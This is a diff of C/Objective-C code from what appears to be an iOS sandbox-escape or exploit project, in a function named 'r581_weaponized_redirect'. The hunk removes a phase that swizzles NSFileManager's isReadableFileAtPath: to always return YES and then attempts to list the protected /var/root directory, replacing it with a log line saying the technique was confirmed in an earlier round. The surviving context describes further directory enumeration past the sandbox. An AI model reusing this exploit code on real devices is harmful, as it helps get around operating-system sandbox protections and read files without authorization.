@@ -42593,57 +42593,9 @@ void r581_weaponized_redirect(void) {
 
     if (g_log) fflush(g_log);
 
-    /* Phase 5: Try method swizzle (ObjC runtime — no PAC issue) */
-    rlog("\n--- Phase 5: ObjC method swizzle ---\n");
+    /* Phase 5: Skipped (ObjC swizzle confirmed in Round 580) */
+    rlog("\n--- Phase 5: Skipped (confirmed in R580) ---\n");
     if (g_log) fflush(g_log);
-
-    Class fm_class = objc_getClass("NSFileManager");
-    SEL readable_sel = sel_registerName("isReadableFileAtPath:");
-    Method fm_method = class_getInstanceMethod(fm_class, readable_sel);
-    if (fm_method) {
-        IMP orig_imp = method_getImplementation(fm_method);
-        rlog("Original isReadableFileAtPath: IMP = %p\n", (void *)orig_imp);
-
-        /* Swizzle to always return YES */
-        IMP new_imp = imp_implementationWithBlock((id)((void *)^BOOL(id self, id p) {
-            return YES;
-        }));
-        method_setImplementation(fm_method, new_imp);
-
-        /* Test */
-        id fm = ((id (*)(Class, SEL))objc_msgSend)(fm_class, sel_registerName("defaultManager"));
-        id root_path = ((id (*)(Class, SEL, const char *))objc_msgSend)(
-            objc_getClass("NSString"), sel_registerName("stringWithUTF8String:"), "/var/root");
-        BOOL result = ((BOOL (*)(id, SEL, id))objc_msgSend)(fm, readable_sel, root_path);
-        rlog("isReadableFileAtPath:/var/root after swizzle: %d\n", result);
-
-        if (result) {
-            rlog("*** OBJC METHOD SWIZZLE CONFIRMED ***\n");
-
-            /* Now try actual file operations through NSFileManager */
-            SEL contents_sel = sel_registerName("contentsOfDirectoryAtPath:error:");
-            id contents = ((id (*)(id, SEL, id, id *))objc_msgSend)(
-                fm, contents_sel, root_path, NULL);
-            if (contents) {
-                unsigned long cnt = ((unsigned long (*)(id, SEL))objc_msgSend)(
-                    contents, sel_registerName("count"));
-                rlog("*** /var/root directory listing: %lu entries ***\n", cnt);
-                for (unsigned long i = 0; i < cnt && i < 10; i++) {
-                    id item = ((id (*)(id, SEL, unsigned long))objc_msgSend)(
-                        contents, sel_registerName("objectAtIndex:"), i);
-                    const char *str = ((const char * (*)(id, SEL))objc_msgSend)(
-                        item, sel_registerName("UTF8String"));
-                    if (str) rlog("  %s\n", str);
-                }
-            } else {
-                rlog("contentsOfDirectoryAtPath returned nil (kernel sandbox)\n");
-            }
-        }
-
-        /* Restore */
-        method_setImplementation(fm_method, orig_imp);
-        rlog("Restored original IMP\n");
-    }
 
     /* Phase 6: Enumerate accessible directories via direct syscall */
     rlog("\n--- Phase 6: Directory enumeration via sandbox-allowed paths ---\n");
